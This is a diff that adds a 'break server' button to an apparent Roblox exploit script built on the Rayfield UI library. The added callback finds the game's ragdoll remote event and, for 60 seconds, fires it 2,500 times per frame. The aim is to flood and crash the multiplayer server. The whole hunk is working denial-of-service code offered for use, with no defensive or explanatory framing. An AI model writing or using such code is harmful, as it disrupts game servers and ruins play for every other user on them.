@@ -6689,3 +6689,58 @@ VisualsTab:CreateToggle({
 		ApplyShaders(Value)
 	end
 })
+
+-- break server
+
+ServerTab:CreateButton({
+	Name = "break server",
+	Callback = function()
+		local charEvents = ReplicatedStorage:FindFirstChild("CharacterEvents")
+		local remote = ragdollRemoteEvent or (charEvents and (charEvents:FindFirstChild("RagdollRemote") or charEvents:FindFirstChild("Ragdoll")))
+		if not remote then
+			Rayfield:Notify({Title = "Break Server", Content = "Ragdoll remote not found!", Duration = 4})
+			return
+		end
+
+		local char = LocalPlayer.Character
+		local hrp = char and char:FindFirstChild("HumanoidRootPart")
+		local hum = char and char:FindFirstChildOfClass("Humanoid")
+		if not hrp or not hum or hum.Health == 0 then
+			Rayfield:Notify({Title = "Break Server", Content = "Character unavailable!", Duration = 4})
+			return
+		end
+
+		Rayfield:Notify({Title = "Break Server", Content = "Running high-speed ragdoll spam for 60s...", Duration = 5})
+
+		task.spawn(function()
+			local duration = 60
+			local startClock = os.clock()
+			local batchSize = 2500
+
+			while (os.clock() - startClock) < duration do
+				local currentChar = LocalPlayer.Character
+				local currentHRP = currentChar and currentChar:FindFirstChild("HumanoidRootPart")
+				local currentHum = currentChar and currentChar:FindFirstChildOfClass("Humanoid")
+				if not currentHRP or not currentHum or currentHum.Health == 0 then
+					break
+				end
+
+				for _ = 1, batchSize do
+					remote:FireServer(currentHRP, 0)
+				end
+
+				RunService.Heartbeat:Wait()
+			end
+
+			local finalChar = LocalPlayer.Character
+			local finalHum = finalChar and finalChar:FindFirstChildOfClass("Humanoid")
+			if finalHum and finalHum.Health > 0 then
+				finalHum.Sit = true
+				task.wait(0.1)
+				finalHum.Sit = false
+			end
+
+			Rayfield:Notify({Title = "Break Server", Content = "Finished 60s ragdoll burst.", Duration = 5})
+		end)
+	end,
+})
